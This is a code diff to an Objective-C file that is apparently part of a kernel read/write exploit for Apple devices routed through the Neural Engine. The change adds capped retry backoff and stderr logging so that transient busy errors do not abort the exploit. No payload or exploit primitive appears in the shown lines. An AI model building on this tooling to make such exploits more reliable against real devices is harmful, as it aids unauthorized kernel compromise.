@@ -10,9 +10,19 @@
 #import <unistd.h>
 
 static NSString *const KRWTransportErrorDomain = @"com.0xjohnny.krw.transport";
-static const NSUInteger KRWLoadRetryLimit = 5;
+static const NSUInteger KRWLoadRetryLimit = 12;
 static const NSUInteger KRWPendingUnloadHighWater = 4;
 static const useconds_t KRWLoadRetryDelayUS = 400 * 1000;
+static const useconds_t KRWLoadRetryDelayMaxUS = 2500 * 1000;
+
+/* The ANE answers "no ANE resources (transient; retry)" (code 54) while other
+ * system ML work or our own unload window occupies the hardware.  Retry with a
+ * growing delay (0.4 s, 0.8 s, ... capped at 2.5 s) so a short-lived busy
+ * period does not abort the whole exploit; total budget is about 24 s. */
+static useconds_t KRWLoadRetryDelayForAttempt(NSUInteger attempt) {
+    useconds_t delay = KRWLoadRetryDelayUS * (useconds_t)attempt;
+    return delay > KRWLoadRetryDelayMaxUS ? KRWLoadRetryDelayMaxUS : delay;
+}
 static const int64_t KRWUnloadDelayNS = 1500 * NSEC_PER_MSEC;
 static const NSTimeInterval KRWLoadAdmissionTimeout = 180.0;
 static const NSTimeInterval KRWCloneLoadTimeout = 60.0;
@@ -1024,12 +1034,19 @@ static BOOL KRWDirectLoadClonedModel(
             attempt == KRWLoadRetryLimit) {
             break;
         }
+        useconds_t cloneDelayUS = KRWLoadRetryDelayForAttempt(attempt);
         KRWAppendLoadJournal([NSString stringWithFormat:
             @"CLONE_RETRY seq=%lu completed_attempt=%lu next_attempt=%lu delay_ms=%u tag=%@",
             (unsigned long)sequence, (unsigned long)attempt,
             (unsigned long)(attempt + 1),
-            (unsigned int)(KRWLoadRetryDelayUS / 1000), tag]);
-        usleep(KRWLoadRetryDelayUS);
+            (unsigned int)(cloneDelayUS / 1000), tag]);
+        fprintf(stderr,
+            "KRW TRANSPORT LOAD_RETRY path=clone seq=%lu attempt=%lu/%lu delay_ms=%u tag=%s error=%s\n",
+            (unsigned long)sequence, (unsigned long)attempt,
+            (unsigned long)KRWLoadRetryLimit,
+            (unsigned int)(cloneDelayUS / 1000),
+            tag.UTF8String ?: "?", KRWErrorChain(loadError).UTF8String ?: "?");
+        usleep(cloneDelayUS);
     }
     uint64_t loadEnded = mach_continuous_time();
     static mach_timebase_info_data_t timebase;
@@ -1198,12 +1215,20 @@ static BOOL KRWDirectLoadClonedModel(
                     attempt == KRWLoadRetryLimit) {
                     break;
                 }
+                useconds_t retryDelayUS = KRWLoadRetryDelayForAttempt(attempt);
                 KRWAppendLoadJournal([NSString stringWithFormat:
                     @"RETRY seq=%lu completed_attempt=%lu next_attempt=%lu delay_ms=%u reason=no-ane-resources",
                     (unsigned long)_sequence, (unsigned long)attempt,
                     (unsigned long)(attempt + 1),
-                    (unsigned int)(KRWLoadRetryDelayUS / 1000)]);
-                usleep(KRWLoadRetryDelayUS);
+                    (unsigned int)(retryDelayUS / 1000)]);
+                fprintf(stderr,
+                    "KRW TRANSPORT LOAD_RETRY seq=%lu attempt=%lu/%lu delay_ms=%u tag=%s error=%s\n",
+                    (unsigned long)_sequence, (unsigned long)attempt,
+                    (unsigned long)KRWLoadRetryLimit,
+                    (unsigned int)(retryDelayUS / 1000),
+                    tag.UTF8String ?: "?",
+                    KRWErrorChain(loadError).UTF8String ?: "?");
+                usleep(retryDelayUS);
             }
             uint64_t loadEnded = mach_continuous_time();
             static mach_timebase_info_data_t timebase;
